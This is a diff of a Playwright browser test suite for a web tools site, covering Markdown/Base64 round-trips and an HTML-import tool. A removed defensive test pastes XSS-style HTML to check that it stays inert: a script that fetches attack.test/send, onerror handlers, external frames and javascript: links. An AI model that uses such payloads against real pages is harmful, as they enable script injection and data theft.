-                chooser.value.set_files({'name': 'mine.md', 'mimeType': 'text/markdown', 'buffer': '# 巻物\n\nheader gave this file\n'.encode()})
-                sync_api.expect(page.locator('#rich-markdown-source')).to_have_value('# 巻物\n\nheader gave this file\n')
-                page.click(saves + ' > summary')                                                                   # 💾 its formats are rows it declares
-                assert page.locator(saves + ' [data-chrome-io-row]').count() == 0
-                assert page.locator(saves + ' [data-chrome-action]:visible').all_text_contents() == [
-                    '📝 Markdown', '📄 Word', '📽 PowerPoint', '📊 Excel', '📃 TXT（原稿）',
-                    '🧮 CSV（最初の表）', '🧾 JSON（最初のJSONコード）']
-                page.goto(f'{origin}/tools/#html-import')                                                          # 🖼 a framed tool
-                page.wait_for_function("uiViews.current === 'html-import'")
-                frame = page.frame_locator('#html-import iframe')
-                frame.locator('#status').wait_for()
-                sync_api.expect(frame.locator('#file-input')).to_be_hidden()
-                sync_api.expect(frame.locator('label[for="file-input"]')).to_be_hidden()
-                page.click(opens + ' > summary')
-                assert page.locator(opens + ' [data-chrome-io-row] label').all_text_contents() == ['📄 HTML']
-                page.click(saves + ' > summary')                                                                   # the sample is loaded: its result can be saved
-                sync_api.expect(page.locator(saves + ' [data-chrome-io-row] a')).to_have_text(['🧾 結果 JSON'])
+                    page.locator(opens + ' [data-chrome-io-row] label').filter(has_text='📝 Markdown').click()
+                chooser.value.set_files({'name': 'mine.md', 'mimeType': 'text/markdown', 'buffer': source.encode()})
+                sync_api.expect(page.locator('#rich-markdown-source')).to_have_value(source)
+                page.click(saves + ' > summary')                                                                   # 💾 the same formats, in the same order
+                assert page.locator(saves + ' [data-chrome-action]:visible').all_text_contents() == list(rich.SAVES.values())
+                cam.hold(500)
+                with page.expect_download(timeout=60000) as download:
+                    page.click(saves + ' [data-chrome-action="base64"]')
+                assert download.value.suggested_filename == '巻物.md.b64'
+                coded = Path(download.value.path()).read_bytes()
+                assert base64.b64decode(coded).decode('utf-8') == source and max(map(len, coded.splitlines())) <= 76
+                page.fill('#rich-markdown-source', '# 別の原稿\n')
                 page.click(opens + ' > summary')
                 with page.expect_file_chooser() as chooser:
-                    page.click(opens + ' [data-chrome-io-row] label')
-                chooser.value.set_files({'name': 'mine.html', 'mimeType': 'text/html', 'buffer': '<main><h1>巻物</h1><p>header gave this file</p></main>'.encode()})
-                sync_api.expect(frame.locator('#body-result')).to_contain_text('header gave this file')
-                page.click(saves + ' > summary')
-                with page.expect_download() as download:
-                    page.click(saves + ' [data-chrome-io-row] a')
-                assert json.loads(Path(download.value.path()).read_text(encoding='utf-8'))['input'] == {'kind': 'file', 'name': 'mine.html'}
+                    page.locator(opens + ' [data-chrome-io-row] label').filter(has_text='🧬 Base64').click()
+                chooser.value.set_files({'name': '巻物.md.b64', 'mimeType': 'text/plain', 'buffer': coded})
+                sync_api.expect(page.locator('#rich-markdown-source')).to_have_value(source)                        # 🧬 back as the same manuscript
+                cam.hold(500)
+                layer, view = page.locator('#rich-markdown-layer'), page.locator('#rich-markdown-layer-view')       # 🔍 by the tabs
+                assert layer.locator('option').all_text_contents() == list(rich.LAYERS.values())
+                sync_api.expect(view).to_be_hidden()
+                layer.select_option('outline')
+                sync_api.expect(view).to_be_visible()
+                sync_api.expect(view).to_contain_text('#guide')
+                cam.hold(600)
+                layer.select_option('base64')
+                sync_api.expect(view).to_contain_text('SHA-256')
+                cam.hold(600)
+                layer.select_option('')
+                sync_api.expect(view).to_be_hidden()
+                page.goto(f'{origin}/tools/#handbook')                                                             # 📗 the other tab of the group
+                page.wait_for_function("uiViews.current === 'handbook'")
+                cam.hold(600)
+                gif = ui.encode_gif(cam.shots, width=392)
             finally:
                 browser.close()
-    assert errors == []
+    assert errors == [] and gif[:6] == b'GIF89a'
+    target = ui.gif_targets(ROOT / 'test-results' / 'tools', ['tools-better-than-word-formats-and-layers'], run_details=['timestamp'])
+    target['tools-better-than-word-formats-and-layers'].write_bytes(gif)
 
 
 def test_the_one_screen_keeps_one_owner_per_id():
@@ -4274,11 +4176,11 @@ def test_the_one_screen_keeps_one_owner_per_id():
     csp = '<meta http-equiv="Content-Security-Policy" content="default-src \'self\'">'                    # 🔒 an app: framed
     shell = PAGES.render_shell(ui, {'tools/a/index.html': (page('<p id="status">'), None),
                                     'tools/heatmap/index.html': (page('<p id="status">'), 'myon-bioinformatics/DRAgoWing'),
-                                    'tools/format-lab/index.html': (page('<i id="own">', ' class="ui-elements"'), 'myon-bioinformatics/myon-bioinformatics'),
+                                    'tools/own/index.html': (page('<i id="own">', ' class="ui-elements"'), 'myon-bioinformatics/myon-bioinformatics'),
                                     'tools/app/index.html': (page('<p id="status"><a href="#status">s</a><a href="../a/">a</a>', head=csp), 'myon-bioinformatics/App')}).decode()
     heatmap = re.search(r'<section id="heatmap"[^>]*><template>(.*?)</template>', shell, re.S)[1]
     assert '⏸' in heatmap and 'id がほかとぶつかるので、ここでは開かない（status）' in heatmap and 'id="status"' not in heatmap
-    assert '<section id="format-lab" class="ui-elements" data-ui-view' in shell and '<i id="own">' in shell
+    assert '<section id="own" class="ui-elements" data-ui-view' in shell and '<i id="own">' in shell
     assert '<p id="status">' in shell and shell.count('id="status"') == 1
     framed = re.search(r'<section id="app"[^>]*><template><iframe[^>]*\bsrcdoc="([^"]*)"', shell, re.S)   # 🖼️ an app that owns its document: framed,
     assert framed and 'data-routes' not in shell[framed.start() - 200:framed.start()]                    # its own ids (status is the joined panel's)
@@ -4295,248 +4197,6 @@ def test_the_skip_link_is_added_once_and_only_to_a_page_with_the_header():
     built = PAGES.add_site_chrome(plain, 'tools/index.html', title='MYON')
     assert built.count('class="ui-skip-content"') == 1 and built.index('class="ui-skip-content"') < built.index('class="ui-board"')
     assert PAGES.add_skip_link(built) == built                                       # twice: still once
-
-
-# 🌐 The HTML import in a browser (the tests/html-import.spec.js that was): the framed #html-import of the one screen, from paste
-# or file to the download, on a desktop and a phone. HTML_IMPORT_BROWSERS names the engines (Dockerfile.html-import: chromium,
-# webkit); HTML_TOOL_BASE_URL points them at the published site, otherwise the staged one is served here. A screenshot per engine
-# and device goes to HTML_IMPORT_EVIDENCE.
-HTML_IMPORT_ENGINES = __import__('os').environ.get('HTML_IMPORT_BROWSERS', 'chromium').split(',')
-HTML_IMPORT_INPUT = '<article class="markdown-body"><h1>見出し</h1><p>本文 <b>日本語</b></p><a href="/ref">参照</a></article>'
-HTML_IMPORT_SOURCE = 'https://example.test/dir/page'
-DOCUMENT_WORKSHOP_LINK = '.portal-card a[href="./tools/#rich-markdown"]'  # one public entrance
-HTML_IMPORT_DEVICES = {'desktop': {'viewport': {'width': 1440, 'height': 900}},
-                       'mobile': {'viewport': {'width': 390, 'height': 844}, 'is_mobile': True, 'has_touch': True}}
-
-
-def _html_import(engine, device='desktop'):
-    """🧪 (base, context, page, expect, frame()) for one engine and device; frame() opens the import, where the published front
-    page's link points (a move is published after it merges) or the screen's #html-import here, and fills the source URL."""
-    import contextlib, os
-    from urllib.parse import urljoin
-    sync_api = pytest.importorskip('playwright.sync_api')
-    from btk import serve_static
-
-    @contextlib.contextmanager
-    def session():
-        base = os.environ.get('HTML_TOOL_BASE_URL', '').rstrip('/')
-        with serve_static(None if base else SITE) as origin:
-            base = base or origin
-            with sync_api.sync_playwright() as playwright:
-                kind = getattr(playwright, engine)
-                try:
-                    browser = kind.launch()                                           # the headless shell (Docker installs only it)
-                except Exception:
-                    if engine != 'chromium':
-                        raise
-                    browser = kind.launch(channel='chromium')
-                try:
-                    context = browser.new_context(accept_downloads=True, **HTML_IMPORT_DEVICES[device])
-                    page = context.new_page()
-                    page.set_default_timeout(30000)
-                    sync_api.expect.set_options(timeout=30000)
-
-                    def frame():
-                        page.goto(base + '/tools/#html-import')
-                        name, framed = 'html-import', page.main_frame
-                        if name:
-                            page.wait_for_function('n => document.querySelector(`#${n} iframe`)?.dataset.ready', arg=name)
-                            framed = page.locator(f'#{name} iframe').element_handle().content_frame()
-                        framed.locator('#source-url').fill(HTML_IMPORT_SOURCE)
-                        return framed
-                    yield base, context, page, sync_api.expect, frame
-                finally:
-                    browser.close()
-    return session()
-
-
-def _html_import_pasted(expect, f, html=HTML_IMPORT_INPUT):
-    f.locator('#html-input').fill(html)
-    f.locator('#paste-load').click()
-    expect(f.locator('#status')).to_contain_text('抽出しました')
-
-
-def _html_import_download(page, f):
-    """The result JSON, saved the way the page offers it: 💾 in the header (the tool's own button is out of sight there), or the
-    tool's button on a site that has not taken that header yet (HTML_TOOL_BASE_URL may name a site published before it)."""
-    with page.expect_download() as downloaded:
-        if f.locator('#download').is_visible():
-            f.locator('#download').click()
-        else:
-            page.click('.ui-chrome [data-menu="save"] > summary')
-            page.click('.ui-chrome [data-menu="save"] [data-chrome-io-row] a:has-text("結果 JSON")')
-    return json.loads(Path(downloaded.value.path()).read_text(encoding='utf-8'))
-
-
-@pytest.mark.parametrize('device', list(HTML_IMPORT_DEVICES))
-@pytest.mark.parametrize('engine', HTML_IMPORT_ENGINES)
-def test_html_import_in_a_browser_pastes_extracts_downloads_and_clears(engine, device, tmp_path):
-    """📥 paste → extraction → conditions → download → clear: the snapshot keeps no HTML and stays the same when only the
-    conditions change; an unsupported selector disables the download; nothing overflows sideways."""
-    import os
-    with _html_import(engine, device) as (base, context, page, expect, frame):
-        f = frame()
-        assert f.locator('#profile').evaluate('el => getComputedStyle(el).colorScheme') == 'dark'
-        _html_import_pasted(expect, f)
-        expect(f.locator('#body-result')).to_have_text('見出し 本文 日本語 参照')
-        expect(f.locator('#links-result')).to_contain_text('https://example.test/ref')
-        first = _html_import_download(page, f)
-        assert first['snapshot']['schema'] == 'html-snapshot/1' and first['snapshot']['fetched_at'] is None and 'html' not in first['snapshot']
-        f.locator('#html-input').fill('<p>not loaded</p>')
-        f.locator('#source-url').fill('https://changed.test/')
-        f.locator('#selector').fill('article > p')
-        f.locator('#apply').click()
-        expect(f.locator('#body-result')).to_have_text('本文 日本語')
-        second = _html_import_download(page, f)
-        assert second['snapshot'] == first['snapshot'] and second['extraction']['source_url'] == HTML_IMPORT_SOURCE
-        f.locator('#selector').fill('[id]')
-        f.locator('#apply').click()
-        expect(f.locator('#status')).to_contain_text('unsupported selector syntax')
-        expect(f.locator('#download')).to_be_disabled()
-        f.locator('#selector').fill('')
-        f.locator('#profile').select_option('github-readme')
-        f.locator('#apply').click()
-        expect(f.locator('#body-result')).to_contain_text('見出し')
-        assert f.evaluate('() => document.documentElement.scrollWidth <= innerWidth')
-        f.locator('#html-input').fill(HTML_IMPORT_INPUT)
-        f.locator('#source-url').fill(HTML_IMPORT_SOURCE)
-        evidence = Path(os.environ.get('HTML_IMPORT_EVIDENCE') or tmp_path)
-        evidence.mkdir(parents=True, exist_ok=True)
-        page.screenshot(path=str(evidence / f'{engine}-{device}.png'), full_page=True)
-        f.locator('#clear').click()
-        expect(f.locator('#body-result')).to_be_empty()
-        expect(f.locator('#html-input')).to_have_value('')
-        expect(f.locator('#download')).to_be_disabled()
-
-
-@pytest.mark.parametrize('device', list(HTML_IMPORT_DEVICES))
-@pytest.mark.parametrize('engine', HTML_IMPORT_ENGINES)
-def test_html_import_in_a_browser_reads_a_file_once(engine, device):
-    """📄 A file is read once and never again when only the conditions change."""
-    with _html_import(engine, device) as (base, context, page, expect, frame):
-        f = frame()
-        f.evaluate('() => { window.fileReads = 0; const read = File.prototype.arrayBuffer;'
-                   ' File.prototype.arrayBuffer = function () { window.fileReads++; return read.call(this); }; }')
-        f.locator('#file-input').set_input_files({'name': 'sample.html', 'mimeType': 'text/html', 'buffer': HTML_IMPORT_INPUT.encode()})
-        expect(f.locator('#body-result')).to_contain_text('日本語')
-        assert _html_import_download(page, f)['input'] == {'kind': 'file', 'name': 'sample.html'}
-        f.evaluate("() => { File.prototype.arrayBuffer = () => { throw Error('must not reread'); }; }")
-        f.locator('#selector').fill('h1')
-        f.locator('#apply').click()
-        expect(f.locator('#body-result')).to_have_text('見出し')
-        assert f.evaluate('() => window.fileReads') == 1
-
-
-@pytest.mark.parametrize('engine', HTML_IMPORT_ENGINES)
-def test_html_import_in_a_browser_matches_the_shared_fixtures(engine):
-    """🤝 The browser's extract.mjs gives what tests/fixtures/html-import/cases.json says (the Python side reads the same cases),
-    errors included."""
-    with _html_import(engine) as (base, context, page, expect, frame):
-        f = frame()
-        for case in CASES:
-            observed = f.evaluate("""async c => { const {parseHTML, extract} = await import('/tools/html-import/extract.mjs');
-                try { return {result: extract(parseHTML(c.html), c.url, c.profile, c.selector)}; } catch (e) { return {error: e.message}; } }""", case)
-            assert observed == ({'error': case['error']} if case.get('error') else {'result': case['expected']}), case['name']
-
-
-@pytest.mark.parametrize('engine', HTML_IMPORT_ENGINES)
-def test_html_import_in_a_browser_keeps_the_input_inert(engine):
-    """🧯 The input's scripts, handlers, frames and resources stay inert: no request, no dialog, nothing stored."""
-    with _html_import(engine) as (base, context, page, expect, frame):
-        f = frame()
-        page.wait_for_load_state('networkidle')
-        requests, dialogs = [], []
-        page.on('request', lambda sent: requests.append(sent.url))
-
-        def dismissed(dialog):
-            dialogs.append(dialog.message)
-            dialog.dismiss()
-        page.on('dialog', dismissed)
-        f.evaluate("() => { window.inputExecuted = false; for (const key of ['localStorage', 'sessionStorage']) window[key].clear(); }")
-        _html_import_pasted(expect, f, '<article><h1>Safe</h1><p onclick="window.inputExecuted=true">Text</p>'
-                            '<img src="https://attack.test/img" onerror="window.inputExecuted=true"><iframe src="https://attack.test/frame"></iframe>'
-                            '<link rel="stylesheet" href="https://attack.test/style"><script>window.inputExecuted=true;fetch(\'https://attack.test/send\');'
-                            "alert('bad')</script><style>@import 'https://attack.test/css';</style><template><p>hidden</p></template>"
-                            '<noscript>hidden</noscript><a href="javascript:alert(1)">bad link</a></article>')
-        f.locator('#selector').fill('p')
-        f.locator('#apply').click()
-        expect(f.locator('#body-result')).to_have_text('Text')
-        assert f.evaluate('() => window.inputExecuted') is False and dialogs == [] and requests == []
-        assert f.evaluate('() => [localStorage.length, sessionStorage.length]') == [0, 0]
-        assert f.locator('#body-result script,#body-result img,#body-result iframe').count() == 0
-
-
-@pytest.mark.parametrize('engine', HTML_IMPORT_ENGINES)
-def test_html_import_in_a_browser_clears_stale_downloads_on_failures(engine):
-    """⚠️ Bad UTF-8, over 2 MiB, a non-HTTP(S) URL and nesting deeper than 128 each stop with the download disabled or said why."""
-    with _html_import(engine) as (base, context, page, expect, frame):
-        f = frame()
-        _html_import_pasted(expect, f)
-        f.locator('#file-input').set_input_files({'name': 'bad.html', 'mimeType': 'text/html', 'buffer': b'\xff\xfe'})
-        expect(f.locator('#download')).to_be_disabled()
-        f.locator('#file-input').set_input_files({'name': 'big.html', 'mimeType': 'text/html', 'buffer': b'A' * (2 * 1024 * 1024 + 1)})
-        expect(f.locator('#status')).to_contain_text('2 MiB')
-        f.locator('#source-url').fill('javascript:alert(1)')
-        f.locator('#paste-load').click()
-        expect(f.locator('#status')).to_contain_text('HTTP(S)')
-        f.locator('#source-url').fill(HTML_IMPORT_SOURCE)
-        f.locator('#html-input').fill('<div>' * 129 + 'text' + '</div>' * 129)
-        f.locator('#paste-load').click()
-        expect(f.locator('#status')).to_contain_text('128')
-
-
-@pytest.mark.parametrize('engine', HTML_IMPORT_ENGINES)
-def test_html_import_in_a_browser_is_in_the_document_workshop(engine):
-    """🏠 One entrance, then the provider's shared tabs; each tab activates its own view."""
-    with _html_import(engine) as (base, context, page, expect, frame):
-        page.goto(base + '/')
-        link = page.locator(DOCUMENT_WORKSHOP_LINK).first
-        expect(link).to_be_visible()
-        expect(page.locator('.portal-card a[href$="#html-import"], .portal-card a[href$="#format-lab"]')).to_have_count(0)
-        expect(page.locator('a[href$="#chat"]').first).to_be_visible()
-        expect(page.locator('a[href$="#slide-studio"]').first).to_be_visible()
-        link.click()
-        group = page.locator('[data-ui-view-group="rich-markdown"]')
-        expect(group).to_be_visible()
-        for name in ('html-import', 'format-lab', 'rich-markdown'):
-            tab = group.locator(f'a[data-ui-nav="{name}"]')
-            tab.click()
-            expect(tab).to_have_attribute('aria-current', 'page')
-            expect(page.locator(f'section[data-ui-view][id="{name}"]')).to_be_visible()
-        page.goto(base + '/tools/#maps')
-        expect(group).to_be_hidden()
-
-
-@pytest.mark.parametrize('device', list(HTML_IMPORT_DEVICES))
-@pytest.mark.parametrize('engine', HTML_IMPORT_ENGINES)
-def test_html_import_in_a_browser_opens_the_source_only_on_a_tap(engine, device):
-    """🔗 The chosen source opens only on a tap, in a new tab with no opener and no referrer; an unsafe URL gets no link."""
-    with _html_import(engine, device) as (base, context, page, expect, frame):
-        f = frame()
-        _html_import_pasted(expect, f)
-        page.wait_for_load_state('networkidle')
-        requests, seen = [], {}
-        context.on('request', lambda sent: requests.append(sent.url))
-
-        def fulfilled(route):
-            seen['referer'] = route.request.headers.get('referer')
-            route.fulfill(content_type='text/html', body='<h1>Selected source</h1>')
-        context.route('https://source.example/chosen-source', fulfilled)
-        f.locator('#source-url').fill('https://source.example/chosen-source')
-        expect(f.locator('#source-open')).to_be_visible()
-        assert requests == []
-        with context.expect_page() as opened:
-            f.locator('#source-open').click()
-        popup = opened.value
-        popup.wait_for_load_state()
-        assert popup.url == 'https://source.example/chosen-source'
-        assert popup.evaluate('() => window.opener') is None and seen.get('referer') is None
-        popup.close()
-        expect(f.locator('#body-result')).to_have_text('見出し 本文 日本語 参照')
-        for invalid in ('javascript:alert(1)', 'ftp://example.test/', 'https://user:secret@example.test/', 'https://example.test\\bad'):
-            f.locator('#source-url').fill(invalid)
-            expect(f.locator('#source-open')).to_be_hidden()
-            assert f.locator('#source-open').get_attribute('href') is None, invalid
 
 
 def test_makimono_is_described_as_capability_integration_not_an_mcp_lab():
